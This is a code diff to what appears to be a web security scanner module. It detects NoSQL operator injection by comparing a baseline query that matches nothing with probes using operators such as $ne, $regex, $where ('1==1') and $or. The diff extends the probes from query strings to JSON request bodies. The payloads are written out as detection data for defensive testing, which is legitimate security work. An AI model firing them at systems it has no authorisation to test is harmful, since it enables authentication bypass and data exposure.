@@ -15,7 +15,7 @@ attempted.
 
 from urllib.parse import urlencode, urlparse, urlunparse
 
-from core.probe_targets import iter_probe_points
+from core.probe_targets import iter_probe_points, point_request
 from modules.base import BaseModule
 from tools.wrappers import curl
 
@@ -24,12 +24,22 @@ from tools.wrappers import curl
 # everything when it is. Two shapes per operator: `param[$op]=` for
 # backends fed by Express-style nested query parsing, and a JSON
 # operator object as the value for backends that decode values.
-OPERATOR_PROBES = ("$gt", "$ne", "$regex", "$in")
+OPERATOR_PROBES = ("$gt", "$ne", "$regex", "$in", "$where", "$or")
 
 # A value that matches nothing on a sane backend. If even the baseline
 # returns rows, the endpoint lists without filtering and there is no
 # differential to measure — skip, do not claim.
 BASELINE_VALUE = "zzz_no_such_value_9f8"
+
+# Per-operator "matches everything" value, sent in the JSON-operator shape.
+OPERATOR_VALUES = {
+    "$gt": "",
+    "$regex": "",
+    "$ne": BASELINE_VALUE,
+    "$in": [BASELINE_VALUE],
+    "$where": "1==1",
+    "$or": [{"$ne": None}],
+}
 
 
 class NoSQLScan(BaseModule):
@@ -61,10 +71,16 @@ class NoSQLScan(BaseModule):
         for point in points:
             if _time_guard.monotonic() >= _stop_at:
                 break
-            if point.get("method", "GET") != "GET":
-                continue
-            if await self._test_query_operators(point):
-                reported += 1
+            method = str(point.get("method", "GET")).upper()
+            if method == "GET":
+                if await self._test_query_operators(point):
+                    reported += 1
+            elif method in ("POST", "PUT", "PATCH"):
+                if point_request(point, "1").get("location") == "body":
+                    if await self._test_body_operators(point):
+                        reported += 1
+                elif await self._test_query_operators(point):
+                    reported += 1
 
         self.state.complete_module(self.id)
         self.log(f"NoSQL operator injection: {reported} confirmed")
@@ -74,20 +90,55 @@ class NoSQLScan(BaseModule):
         cfg = self.config.get("modules", {}).get(self.id, {})
         return cfg if isinstance(cfg, dict) else {}
 
-    async def _fetch(self, url: str) -> dict:
+    async def _fetch(self, url: str, method: str = "GET",
+                     headers: dict | None = None, data: str = "") -> dict:
+        kwargs = {"output": "full", "timeout": 15}
+        if method and method.upper() != "GET":
+            kwargs["method"] = method.upper()
+        if headers:
+            kwargs["headers"] = headers
+        if data:
+            kwargs["data"] = data
         try:
-            result = await curl(url, output="full", timeout=15)
+            result = await curl(url, **kwargs)
         except Exception:
             return {"status": 0, "body": ""}
         return {"status": result.get("status", 0),
                 "body": result.get("body", "") or ""}
 
+    def _file_finding(self, url: str, param: str, probe_label: str,
+                      where: str, rows: int, response_body: str) -> None:
+        self.state.add_finding(
+            title=f"NoSQL Operator Injection: {param} on {urlparse(url).path or '/'}",
+            severity="HIGH",
+            confidence="CONFIRMED",
+            category="NoSQL Injection",
+            description=(
+                f"Operator probe `{probe_label}` on parameter {param} "
+                f"returned {rows} row(s) where a non-matching value "
+                f"returns none: the operator executes server-side."),
+            evidence=[
+                f"URL: {url} ({where})",
+                f"Baseline ({BASELINE_VALUE}): 0 rows",
+                f"Operator ({probe_label}): {rows} rows",
+                f"Response: {response_body[:300]}",
+            ],
+            remediation="Never pass client-controlled objects to query "
+                        "constructors; validate and cast every operator "
+                        "position to a scalar.",
+            asset_keys=[f"url:{url}"],
+            verified=True,
+            verification={"method": "nosql_operator_differential",
+                          "url": url, "param": param},
+        )
+
     async def _test_query_operators(self, point: dict) -> bool:
         """Baseline (matches nothing) vs operator queries on one point."""
         import json as _json
         url, param = point["url"], point["param"]
+        method = str(point.get("method", "GET")).upper()
         baseline_url = _with_query_value(url, param, BASELINE_VALUE)
-        baseline = await self._fetch(baseline_url)
+        baseline = await self._fetch(baseline_url, method=method)
         if baseline["status"] not in (200, 201):
             return False
         base_rows = _row_count(baseline["body"])
@@ -100,42 +151,55 @@ class NoSQLScan(BaseModule):
         for operator in OPERATOR_PROBES:
             candidates.append((f"{operator}-key",
                                _with_query_key(url, param, operator, "")))
-            payload = {operator: "" if operator in ("$gt", "$regex") else
-                       ("zzz_no_such_value_9f8" if operator == "$ne"
-                        else [BASELINE_VALUE])}
+            payload = {operator: OPERATOR_VALUES[operator]}
             candidates.append((f"{operator}-json",
                                _with_query_value(
                                    url, param, _json.dumps(payload,
                                                            separators=(",", ":")))))
         for label, probe_url in candidates:
-            response = await self._fetch(probe_url)
+            response = await self._fetch(probe_url, method=method)
             if response["status"] not in (200, 201):
                 continue
             rows = _row_count(response["body"])
             if rows is not None and rows > 0:
-                self.state.add_finding(
-                    title=f"NoSQL Operator Injection: {param} on {urlparse(url).path or '/'}",
-                    severity="HIGH",
-                    confidence="CONFIRMED",
-                    category="NoSQL Injection",
-                    description=(
-                        f"Operator probe `{label}` on parameter {param} "
-                        f"returned {rows} row(s) where a non-matching value "
-                        f"returns none: the operator executes server-side."),
-                    evidence=[
-                        f"URL: {probe_url}",
-                        f"Baseline ({BASELINE_VALUE}): 0 rows",
-                        f"Operator ({label}): {rows} rows",
-                        f"Response: {response['body'][:300]}",
-                    ],
-                    remediation="Never pass client-controlled objects to query "
-                                "constructors; validate and cast every operator "
-                                "position to a scalar.",
-                    asset_keys=[f"url:{url}"],
-                    verified=True,
-                    verification={"method": "nosql_operator_differential",
-                                  "url": probe_url, "param": param},
-                )
+                self._file_finding(
+                    url, param, label, f"query {method}", rows,
+                    str(response["body"]))
+                return True
+        return False
+
+    async def _test_body_operators(self, point: dict) -> bool:
+        """POST/PUT/PATCH JSON body points: baseline vs operator objects."""
+        import json as _json
+        url, param = point["url"], point["param"]
+        method = str(point.get("method") or "POST").upper()
+        names = [str(n) for n in (point.get("json_body") or []) if n] \
+            or [param]
+        headers = {"Content-Type": "application/json"}
+
+        def body_for(value) -> str:
+            body = {name: "1" for name in names}
+            body[param] = value
+            return _json.dumps(body)
+
+        baseline = await self._fetch(url, method=method, headers=headers,
+                                     data=body_for(BASELINE_VALUE))
+        if baseline["status"] not in (200, 201):
+            return False
+        base_rows = _row_count(baseline["body"])
+        if base_rows is None or base_rows > 0:
+            return False
+        for operator in OPERATOR_PROBES:
+            response = await self._fetch(
+                url, method=method, headers=headers,
+                data=body_for({operator: OPERATOR_VALUES[operator]}))
+            if response["status"] not in (200, 201):
+                continue
+            rows = _row_count(response["body"])
+            if rows is not None and rows > 0:
+                self._file_finding(
+                    url, param, f"{operator}-body",
+                    f"JSON body {method}", rows, str(response["body"]))
                 return True
         return False
 
